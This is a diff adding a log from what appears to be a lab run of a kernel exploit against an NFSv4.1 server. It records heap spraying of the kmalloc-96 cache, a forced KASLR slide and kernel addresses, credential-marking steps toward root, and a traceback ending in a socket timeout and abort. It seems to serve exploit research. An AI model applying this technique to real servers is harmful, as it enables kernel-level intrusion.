@@ -1,0 +1,83 @@
+[shim] zf_exploit3 wire parsers replaced with big-endian versions (chain2.d32 is LE); kernel-struct reads keep d32
+   0.25s [*] tf2_endgame2 host=10.0.3.50:2049 mode=endgame kc=True boot=i12 jsonl=/home/lab/nfs2root/experiments/tf2_i12.jsonl
+   0.25s [J] {"anchor": "0x60", "boot": "i12", "cmd": "/srv/nfs/shared/x", "fill": 512, "guard": true, "host": "10.0.3.50", "kc": true, "kind": "env", "mode": "endgame", "page_offset_base": "0xffff9f1c80000000", "port": 2049, "proof": "/srv/nfs/shared/p", "sac": true, "slide_truth": "0x5400000", "t": 0.25, "text": "0xffffffff86400000", "vmemmap_base": "0xffffe86e00000000"}
+   0.25s [J] {"boot": "i12", "host": "tf2m", "kind": "mark_cred", "mode": "endgame", "t": 0.25, "uid": "0xfffffffe"}
+   0.25s    0.0s [P0] clientid=85500b6be773f57c carrier=85500b6be773f57c0100000000000000 cached=100 maxreqs=4 RECLAIM_COMPLETE=0 fh=01000701e905020000000000f8e0ee1594e18f650000000000000000ea050200b20f816c -- OPEN is gated on the grace period and retried after the hunts
+   0.25s [J] {"boot": "i12", "kind": "slide_forced", "mode": "endgame", "slide": "0x5400000", "src": "truth", "t": 0.252, "truth": "0x5400000"}
+   0.30s    0.1s [F] kmalloc-96 fill: 512 x 42-slot session(s) in 0.05s (512 filler session(s) live) -- before the TF-2b victim
+   0.31s    0.1s [D] mark w=0 -> succ 39 (10076 proven, 68 B copy); hard disarmed (E_OK), next seqid on succ=0x1
+   0.31s    0.1s [D] mark w=1 -> succ 2 (10076 proven, 68 B copy); hard disarmed (E_OK), next seqid on succ=0x1
+   0.33s    0.1s [D] mark w=2 -> succ 35 (10076 proven, 68 B copy); hard disarmed (E_OK), next seqid on succ=0x1
+   0.33s    0.1s [D] mark w=3 -> succ 19 (10076 proven, 68 B copy); hard disarmed (E_OK), next seqid on succ=0x1
+   0.33s    0.1s [D] mark w=4 -> succ 7 (10076 proven, 68 B copy); hard disarmed (E_OK), next seqid on succ=0x1
+   0.34s    0.1s [D] mark w=5 -> succ 6 (10076 proven, 68 B copy); hard disarmed (E_OK), next seqid on succ=0x1
+   0.34s    0.1s [D] mark w=6 -> succ 17 (10076 proven, 68 B copy); hard disarmed (E_OK), next seqid on succ=0x1
+   0.35s    0.1s [D] mark w=7 -> succ 14 (10076 proven, 68 B copy); hard disarmed (E_OK), next seqid on succ=0x1
+   0.35s    0.1s [D] mark w=8 -> succ 32 (10076 proven, 68 B copy); hard disarmed (E_OK), next seqid on succ=0x1
+   0.35s    0.1s [D] mark w=9 -> succ 18 (10076 proven, 68 B copy); hard disarmed (E_OK), next seqid on succ=0x1
+   0.36s    0.1s [D] mark w=10 -> succ 37 (10076 proven, 68 B copy); hard disarmed (E_OK), next seqid on succ=0x1
+   0.36s    0.1s [D] mark w=11 -> succ 29 (10076 proven, 68 B copy); hard disarmed (E_OK), next seqid on succ=0x1
+   0.37s    0.1s [D] mark w=12 -> succ 13 (10076 proven, 68 B copy); hard disarmed (E_OK), next seqid on succ=0x1
+   0.37s    0.1s [D] mark w=13 -> succ 27 (10076 proven, 68 B copy); hard disarmed (E_OK), next seqid on succ=0x1
+   0.37s    0.1s [D] mark w=14 -> succ 22 (10076 proven, 68 B copy); hard disarmed (E_OK), next seqid on succ=0x1
+   0.38s    0.1s [D] mark w=15 -> succ 8 (10076 proven, 68 B copy); hard disarmed (E_OK), next seqid on succ=0x1
+   0.38s    0.1s [D] mark w=16 -> succ 9 (10076 proven, 68 B copy); hard disarmed (E_OK), next seqid on succ=0x1
+   0.39s    0.1s [D] mark w=17 -> succ 23 (10076 proven, 68 B copy); hard disarmed (E_OK), next seqid on succ=0x1
+   0.39s    0.1s [D] mark w=18 -> succ 40 (10076 proven, 68 B copy); hard disarmed (E_OK), next seqid on succ=0x1
+   0.40s    0.1s [D] mark w=19 -> succ 4 (10076 proven, 68 B copy); hard disarmed (E_OK), next seqid on succ=0x1
+   0.40s    0.2s [D] mark w=20 -> succ 34 (10076 proven, 68 B copy); hard disarmed (E_OK), next seqid on succ=0x1
+   0.40s    0.2s [D] mark w=21 -> succ 30 (10076 proven, 68 B copy); hard disarmed (E_OK), next seqid on succ=0x1
+   0.41s    0.2s [D] mark w=22 -> succ 11 (10076 proven, 68 B copy); hard disarmed (E_OK), next seqid on succ=0x1
+   0.41s    0.2s [D] mark w=23 -> succ 10 (10076 proven, 68 B copy); hard disarmed (E_OK), next seqid on succ=0x1
+   0.42s    0.2s [D] mark w=24 -> succ 36 (10076 proven, 68 B copy); hard disarmed (E_OK), next seqid on succ=0x1
+   0.42s    0.2s [D] mark w=25 -> succ 26 (10076 proven, 68 B copy); hard disarmed (E_OK), next seqid on succ=0x1
+   0.43s    0.2s [D] mark w=26 -> succ 31 (10076 proven, 68 B copy); hard disarmed (E_OK), next seqid on succ=0x1
+   0.43s    0.2s [D] mark w=27 -> succ 41 (10076 proven, 68 B copy); hard disarmed (E_OK), next seqid on succ=0x1
+   0.44s    0.2s [D] mark w=28 -> succ 0 (10076 proven, 68 B copy); hard disarmed (E_OK), next seqid on succ=0x1
+   0.44s    0.2s [D] mark w=29 -> succ 5 (10076 proven, 68 B copy); hard disarmed (E_OK), next seqid on succ=0x1
+   0.45s    0.2s [D] mark w=30 -> succ 20 (10076 proven, 68 B copy); hard disarmed (E_OK), next seqid on succ=0x1
+   0.45s    0.2s [D] mark w=31 -> succ 12 (10076 proven, 68 B copy); hard disarmed (E_OK), next seqid on succ=0x1
+   0.46s    0.2s [D] mark w=32 -> succ 3 (10076 proven, 68 B copy); hard disarmed (E_OK), next seqid on succ=0x1
+   0.46s    0.2s [D] mark w=33 -> succ 16 (10076 proven, 68 B copy); hard disarmed (E_OK), next seqid on succ=0x1
+   0.47s    0.2s [D] mark w=34 -> succ 38 (10076 proven, 68 B copy); hard disarmed (E_OK), next seqid on succ=0x1
+   0.47s    0.2s [D] mark w=35 -> succ 28 (10076 proven, 68 B copy); hard disarmed (E_OK), next seqid on succ=0x1
+   0.48s    0.2s [D] w=36: no slot of this session answered 10076: the 0xF60 writer or a foreign successor -- no store ever (status=10067/REP_TOO_BIG_TO_CACHE hits=[])
+   0.48s    0.2s [D] mark w=37 -> succ 21 (10076 proven, 68 B copy); hard disarmed (E_OK), next seqid on succ=0x1
+   0.49s    0.2s [D] mark w=38 -> succ 1 (10076 proven, 68 B copy); hard disarmed (E_OK), next seqid on succ=0x1
+   0.49s    0.2s [D] mark w=39 -> succ 25 (10076 proven, 68 B copy); hard disarmed (E_OK), next seqid on succ=0x1
+   0.49s    0.2s [D] mark w=40 -> succ 15 (10076 proven, 68 B copy); hard disarmed (E_OK), next seqid on succ=0x1
+   0.50s    0.2s [D] mark w=41 -> succ 24 (10076 proven, 68 B copy); hard disarmed (E_OK), next seqid on succ=0x1
+   0.50s [J] {"bad": [36], "boot": "i12", "foreign": 1, "kind": "victim_page_census", "len_bad_eq_0": false, "mode": "endgame", "sid": "85500b6be773f57c0402000000000000", "t": 0.498, "vetoed": 1}
+   0.50s    0.3s [P1] re-primed 41/41 disarmed slot(s) with AUTH_UNIX (uid 4242+idx, 14 gids): the base vote's uid test holds again
+   0.53s    0.3s [P1] victim 85500b6be773f57c0402000000000000 ident <Ident v00 gid=256> (42 primed, 41/42 writers proven by 42 mark(s), 1722 probe(s), 1 vetoed; uid_base 4242)
+   0.53s [J] {"boot": "i12", "gid_base": 256, "ident": "v00", "kind": "victim", "marks": 42, "mode": "endgame", "pairs": 41, "primed": 42, "probes": 1722, "sid": "85500b6be773f57c0402000000000000", "t": 0.526, "uid_base": 4242}
+   0.53s [M] map0 of slot 39 -> 10076/SEQ_FALSE_RETRY: not the 11002 pure-read shape
+   0.53s [M] map1 of slot 2 -> 10076/SEQ_FALSE_RETRY: not the 11002 pure-read shape
+Traceback (most recent call last):
+  File "/home/lab/nfs2root/experiments/./tf2_endgame2.py", line 1759, in main
+    rc = run_endgame(ch, None)
+  File "/home/lab/nfs2root/experiments/./tf2_endgame2.py", line 1416, in run_endgame
+    offmap, _blob0, info = wire_map(ch, sid)
+  File "/home/lab/nfs2root/experiments/./tf2_endgame2.py", line 365, in wire_map
+    ch.arm_candidate(sid, src)
+  File "/home/lab/nfs2root/experiments/zf_exploit3.py", line 2525, in arm_candidate
+    sent = [(lb, self.store(sid, w, tag, lb, succ_idx=t))
+  File "/home/lab/nfs2root/experiments/zf_exploit3.py", line 2525, in <listcomp>
+    sent = [(lb, self.store(sid, w, tag, lb, succ_idx=t))
+  File "/home/lab/nfs2root/experiments/./tf2_endgame2.py", line 1076, in store
+    st = super().store(sid, idx, tag, "%s_r%d" % (label, n), succ,
+  File "/home/lab/nfs2root/experiments/zf_exploit3.py", line 2359, in store
+    st = self.cn.sequence(sid, sq, 1, idx, tag=tag, label=label)[0]
+  File "/home/lab/nfs2root/experiments/./tf2_endgame2.py", line 300, in sequence
+    return orig(sid, seqid, cachethis, slot, tag=tag,
+  File "/home/lab/nfs2root/experiments/zf_exploit3.py", line 1738, in sequence
+    st, body, full = self.call([op_sequence(sid, seqid, cachethis, slot)],
+  File "/home/lab/nfs2root/experiments/zf_exploit3.py", line 1710, in call
+    return self.t.call(compound(tag, ops), cred=cred, label=label)
+  File "/home/lab/nfs2root/experiments/zf_exploit3.py", line 1660, in call
+    return self.recv()
+  File "/home/lab/nfs2root/experiments/fin_quill.py", line 351, in recv
+    h = self.s.recv(4)
+socket.timeout: timed out
+  25.88s [J] {"boot": "i12", "error": "timeout('timed out')", "kind": "abort", "mode": "endgame", "t": 25.882}
+  25.88s [J] {"arms": 3, "boot": "i12", "kind": "done", "march_budget": 256, "marks": 42, "mode": "endgame", "probes": 1722, "rc": 1, "rpc": {"arm1": 3, "arm1_r1": 1, "arm2": 2, "create_session": 1, "create_victim": 1, "disarm": 41, "exchange_id": 1, "export_fh": 1, "fill": 512, "fillprobe": 252, "guard": 1, "lookup_fh": 1, "map0": 1, "map1": 1, "mark": 42, "prime": 42, "probe": 1722, "reclaim_complete": 1, "reprime": 41, "sacrifice": 1, "sacrifice_destroy": 1}, "stages": [], "strict_march": true, "t": 25.882}
